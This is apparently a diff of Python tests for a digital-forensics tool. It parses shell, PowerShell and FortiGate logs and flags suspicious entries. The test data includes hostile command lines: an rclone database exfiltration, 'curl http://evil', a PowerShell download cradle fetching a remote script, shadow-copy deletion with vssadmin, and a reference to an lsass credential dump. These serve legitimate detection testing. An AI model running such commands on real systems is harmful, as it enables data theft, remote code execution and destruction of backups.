@@ -62,11 +62,11 @@ def test_handler_bash_history(tmp_path):
 
     assert r.status == "ok"
     out = (tmp_path / "CSVs" / "art_shell_history.csv").read_text(encoding="utf-8")
-    assert "1,alice,bash,,,ls" in out
-    assert "2,alice,bash,,,whoami" in out
-    assert "1,bob,bash,,,id" in out         # sequential id resets per user
-    assert "2,bob,bash,,,sudo su" in out
-    assert "3,bob,bash,,exfil_tool,rclone copy /srv/db remote:x" in out
+    assert "1,alice,bash,,,,ls" in out
+    assert "2,alice,bash,,,,whoami" in out
+    assert "1,bob,bash,,,,id" in out         # sequential id resets per user
+    assert "2,bob,bash,,,,sudo su" in out
+    assert "3,bob,bash,,yes,exfil_tool,rclone copy /srv/db remote:x" in out
 
 
 def test_runner_idempotent_unless_forced(tmp_path):
@@ -1598,11 +1598,11 @@ def test_handler_bash_multi_shell_and_histtimeformat(tmp_path):
     out = tmp_path / "CSVs"
     lin_bash.run(_ctx(tmp_path, out))
     text = (out / "art_shell_history.csv").read_text(encoding="utf-8")
-    assert "bob,bash,2023-11-14 22:13:20,,whoami" in text
-    assert "bob,bash,,,id" in text
-    assert "bob,bash,2023-11-14 22:14:20,,uname -a" in text
-    assert "bob,zsh,2023-11-14 22:15:20,,curl http://evil" in text   # zsh prefix stripped
-    assert "bob,zsh,,,ls" in text
+    assert "bob,bash,2023-11-14 22:13:20,,,whoami" in text
+    assert "bob,bash,,,,id" in text
+    assert "bob,bash,2023-11-14 22:14:20,,,uname -a" in text
+    assert "bob,zsh,2023-11-14 22:15:20,,,curl http://evil" in text   # zsh prefix stripped
+    assert "bob,zsh,,,,ls" in text
     assert "#1700000000" not in text and "not a time" not in text
 
 
@@ -3944,10 +3944,10 @@ def test_handler_fortigate_drop(tmp_path):
     text = (out / "art_fortigate.csv").read_text(encoding="utf-8")
     lines = text.splitlines()
     assert len(lines) == 1 + 6                                  # header + 6 records (glued split)
-    assert "2019-05-10 18:37:47,2019-05-10 11:37:47,,traffic,forward" in text  # ns epoch -> UTC
-    assert ",admin_login,event,system" in text and "ssh(172.16.200.254)" in text
-    assert ",utm_virus,utm,virus" in text and "EICAR_TEST_FILE" in text
-    assert ",,utm,dns" in text                                  # monitored pass: no flag
+    assert "2019-05-10 18:37:47,2019-05-10 11:37:47,,,traffic,forward" in text  # ns epoch -> UTC
+    assert ",yes,admin_login,event,system" in text and "ssh(172.16.200.254)" in text
+    assert ",yes,utm_virus,utm,virus" in text and "EICAR_TEST_FILE" in text
+    assert ",,,utm,dns" in text                                 # monitored pass: no flag
     assert "IP address added" in text and "FortiExtender system activity" in text
     assert "2019-05-13 23:09:42" in text                        # seconds epoch -> UTC
 
@@ -4001,8 +4001,8 @@ def test_handler_fortigate_csv_export(tmp_path):
     lines = text.splitlines()
     assert len(lines) == 1 + 2
     # ns epoch -> UTC (18:00 local +0200 = 16:00 UTC); values un-quoted cleanly
-    assert "2026-04-26 16:00:00,2026-04-26 18:00:00,,traffic,forward,,accept,198.51.100.7" in text
-    assert ",admin_login,event,system,,," in text and "ssh(10,0,0,9)" in text  # comma-in-value kept
+    assert "2026-04-26 16:00:00,2026-04-26 18:00:00,,,traffic,forward,,accept,198.51.100.7" in text
+    assert ",yes,admin_login,event,system,,," in text and "ssh(10,0,0,9)" in text  # comma-in-value kept
 
 
 def test_handler_fortigate_selfgates(tmp_path):
@@ -4193,12 +4193,12 @@ def test_handler_consolehost_history(tmp_path):
     out = tmp_path / "CSVs"
     win_consolehost.run(_ctx(tmp_path, out))
     text = (out / "art_consolehost.csv").read_text(encoding="utf-8")
-    assert "1,alice,,Get-ChildItem C:\\Temp" in text
-    assert "2,alice,download_cradle,iex (iwr http://10.0.0.9/p.ps1)" in text
-    assert "3,alice,encoded_command," in text
-    assert "4,alice,,Get-Process | Sort-Object CPU" in text     # backtick re-joined
-    assert "1,bob,credential_access," in text                   # comsvcs #24 lsass dump
-    assert "2,bob,shadow_delete,vssadmin delete shadows /all /quiet" in text
+    assert "1,alice,,,Get-ChildItem C:\\Temp" in text
+    assert "2,alice,yes,download_cradle,iex (iwr http://10.0.0.9/p.ps1)" in text
+    assert "3,alice,yes,encoded_command," in text
+    assert "4,alice,,,Get-Process | Sort-Object CPU" in text     # backtick re-joined
+    assert "1,bob,yes,credential_access," in text                   # comsvcs #24 lsass dump
+    assert "2,bob,yes,shadow_delete,vssadmin delete shadows /all /quiet" in text
     assert "`" not in text
 
 
@@ -6009,3 +6009,16 @@ def test_a_memory_image_in_a_vss_named_folder_is_found(tmp_path):
     with image.open("wb") as fh:
         fh.truncate(64 * 1024 * 1024)
     assert memory.find_images(tmp_path) == [image]
+
+
+def test_fortigate_vpn_sessions_are_labelled_but_not_findings():
+    """AE-125: `reason` labels every record worth reading first, `suspicious` all
+    of them but the SSL-VPN sessions -- one per session, context, which would bury
+    report.txt's Findings -- since `suspicious` is what the Findings read."""
+    from artifact_engine.handlers.lin_fortigate import _judge
+
+    vpn = {"type": "event", "subtype": "endpoint", "connection_type": "sslvpn"}
+    bad = {"type": "event", "subtype": "user", "action": "authentication", "status": "failure"}
+    assert _judge(vpn) == ("", "sslvpn_session")
+    assert _judge(bad) == ("yes", "auth_failed")
+    assert _judge({"type": "traffic"}) == ("", "")
